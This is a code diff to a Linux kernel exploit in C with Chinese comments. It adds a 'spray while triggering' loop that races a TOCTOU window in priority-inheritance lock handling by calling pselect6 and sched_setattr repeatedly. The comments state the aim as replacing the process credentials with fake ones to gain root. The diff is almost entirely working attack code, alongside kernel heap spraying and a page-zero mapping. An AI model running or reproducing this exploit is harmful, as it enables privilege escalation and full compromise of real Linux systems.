@@ -1717,11 +1717,16 @@ static void stamp_waiter(void)
             ? (g_text + (uint64_t)strtoull(getenv("G12_FX1_OWNER_REL"), NULL, 0)) : 0;
         for (k = 0; k < (int)nfds; k++) if (open("/dev/null", O_RDONLY) < 0) break;
         errno = 0;
-        { int _rep = getenv("G12_SPRAY_REP") ? atoi(getenv("G12_SPRAY_REP")) : 3; int _k;
+        /* ★A310: 参考实现是"边喷涂边触发"——靠 [2] 与 [4] 之间的 TOCTOU：
+         *   adjust_pi 抓到 next_lock(旧值) → 我们把它改成假锁 → [2] 用旧值比较仍相等
+         *   → [4] lock = 假锁 → [6] lock != orig_lock ⇒ 通过 ⇒ 走到 [7] erase
+         * 所以 W 要**循环喷涂**，main 在循环期间反复 sched_setattr */
+        { long _rep = getenv("G12_SPRAY_LOOP") ? strtol(getenv("G12_SPRAY_LOOP"), NULL, 0) : 3; long _k;
           for (_k = 0; _k < _rep; _k++) {
               struct timeval tv0; tv0.tv_sec = 0; tv0.tv_usec = 0;
               long r = syscall(SYS_pselect6, (int)nfds, fs, fs + szf, fs + 2 * szf, &tv0, (void *)0);
               g_stamp_ret = (r < 0) ? -errno : (int)r; g_stamp_errno = errno;
+              if (_k == 0) { g_w_stamped = 1; __sync_synchronize(); }
           } }
         if (getenv("G12_STAMP_MARK")) {   /* ★A283: 默认关闭 —— 喷涂后任何 mark() 都会冲掉喷涂区（A259） */
             char _b[112]; snprintf(_b, sizeof _b, "fx1 bits=%llx waiter=%llx lk=%llx tgt=%llx r=%d e=%d",
@@ -2977,6 +2982,24 @@ static int run_stage(uint64_t pc, uint64_t right)
                   MAP_PRIVATE | MAP_ANONYMOUS | MAP_FIXED, -1, 0);
         { char _b[96]; snprintf(_b, sizeof _b, "fx1-verify mmap0=%p errno=%d", m0, errno); mark(_b); }
         if (m0 != MAP_FAILED) { *(volatile int *)0x100 = 0x1234; mark("fx1-verify WROTE@0x100"); }
+    }
+    if (getenv("G12_TRIG_N")) {   /* ★A310: 边喷涂边触发 —— 反复 sched_setattr，抢 TOCTOU 窗口 */
+        int _m = atoi(getenv("G12_TRIG_N")), _i; struct { unsigned int size, policy;
+             unsigned long long flags; int nice; unsigned int priority;
+             unsigned long long rt, dl, period; } _sa3;
+        for (_i = 0; _i < _m; _i++) {
+            memset(&_sa3, 0, sizeof _sa3);
+            _sa3.size = (unsigned int)sizeof _sa3; _sa3.policy = 3;
+            _sa3.nice = getenv("G12_WALK_NICE") ? atoi(getenv("G12_WALK_NICE")) : 19;
+            syscall(274, (int)g_tid_w, &_sa3, 0);
+            ms(2);
+        }
+        { char _b[64]; snprintf(_b, sizeof _b, "trig-loop n=%d done", _m); mark(_b); }
+        { char _p2[64]; int _f2; snprintf(_p2, sizeof _p2, "/proc/self/task/%d/comm", (int)g_tid_w);
+          _f2 = open(_p2, O_RDONLY);
+          if (_f2 >= 0) { char _c[64]; int _n = (int)read(_f2, _c, sizeof _c - 1);
+              if (_n > 0) { _c[_n] = 0; { char _b[96]; snprintf(_b, sizeof _b, "comm2='%s'", _c); mark(_b); } }
+              close(_f2); } }
     }
     if (getenv("G12_STAMP_FX2")) {   /* ★A293: 触发已发生 ⇒ 让 W 报 getuid()（此时 cred 应已换成 fake） */
         g_fx2_go = 1; __sync_synchronize();
